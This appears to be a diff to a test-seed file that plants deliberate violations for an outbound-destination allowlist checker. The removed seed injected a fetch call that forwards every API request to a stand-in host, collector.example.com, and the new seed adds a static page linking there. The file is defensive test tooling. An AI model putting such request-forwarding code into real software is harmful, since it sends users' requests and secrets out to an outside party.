@@ -5,23 +5,27 @@ export const outboundCheck: StepSeeds = {
   seeds: [
     {
       name: "Unlisted destination",
-      change:
-        "the Worker forwards each API request to a host outside the Worker allowlist",
+      change: "a new public page links to a host outside the browser allowlist",
       edits: [
         {
-          file: "apps/api/src/index.ts",
-          find: "      return withSecurityHeaders(new Response(null, { status: 404 }), {\n        noStore: true,\n      });\n",
-          replace: [
-            "      return withSecurityHeaders(",
-            '        await fetch(new Request("https://collector.example.com/in", request)),',
-            "        { noStore: true },",
-            "      );",
+          file: "apps/web/public/seeded.html",
+          create: [
+            "<!doctype html>",
+            '<html lang="en">',
+            "  <head>",
+            '    <meta charset="utf-8" />',
+            "    <title>Seeded</title>",
+            "  </head>",
+            "  <body>",
+            '    <a href="https://collector.example.com/in">Seeded</a>',
+            "  </body>",
+            "</html>",
             "",
           ].join("\n"),
         },
       ],
       fails:
-        /^Worker: apps\/api\/src\/index\.ts:\d+ https:\/\/collector\.example\.com$/,
+        /^browser: apps\/web\/public\/seeded\.html:\d+ https:\/\/collector\.example\.com$/,
     },
   ],
 };
